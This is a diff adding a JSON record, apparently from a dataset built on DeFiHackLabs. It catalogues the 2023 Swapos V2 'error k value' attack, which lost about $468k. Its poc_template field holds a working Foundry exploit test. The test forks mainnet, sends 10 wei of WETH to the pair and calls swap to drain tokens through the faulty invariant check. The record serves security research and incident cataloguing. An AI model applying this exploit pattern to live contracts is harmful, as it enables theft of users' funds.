@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230416_swapos_v2",
+  "slug": "swaposv2_errorkvalueatta",
+  "vuln_type": "error k value Attack",
+  "protocol_name": "Swapos V2",
+  "attack_date": "2023-04-16",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Swapos V2 - error k value Attack - Lost: ~$468k - Lost: ~$468k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/CertiKAlert/status/1647530789947469825\n// https://twitter.com/BeosinAlert/status/1647552192243728385\n// @TX\n// https://etherscan.io/address/0x2df07c054138bf29348f35a12a22550230bd1405\n\n// @Contract\n\ninterface SWAPOS {\n    function swap(uint256 amount0Out, uint256 amount1Out, address to, bytes calldata data) external;\n    function getReserves() external view returns (uint112 _reserve0, uint112 _reserve1, uint32 _blockTimestampLast);\n    function balanceOf(\n        address\n    ) external view returns (uint256);\n    function transfer(address to, uint256 value) external returns (bool);\n}\n\ncontract ContractTest is Test {\n    SWAPOS swpToken = SWAPOS(0x09176F68003c06F190ECdF40890E3324a9589557);\n    IWETH private constant WETH = IWETH(payable(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2));\n    SWAPOS swapPos = SWAPOS(0x8ce2F9286F50FbE2464BFd881FAb8eFFc8Dc584f);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 17_057_419);\n        cheats.label(address(WETH), \"weth\");\n        cheats.label(address(swpToken), \"swpToken\");\n    }\n\n    function testExploit() external {\n        WETH.deposit{value: 3 ether}();\n        WETH.transfer(address(swapPos), 10);\n        swapPos.swap(142_658_161_144_708_222_114_663, 0, address(this), \"\");\n        (uint256 _reserve0, uint256 _reserve1, uint32 _blockTimestampLast) = swapPos.getReserves();\n        emit log_named_decimal_uint(\"swapos balance\", _reserve0, 18);\n        emit log_named_decimal_uint(\"ETH balance\", _reserve1, 18);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-04/Swapos_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$468k"
+  }
+}
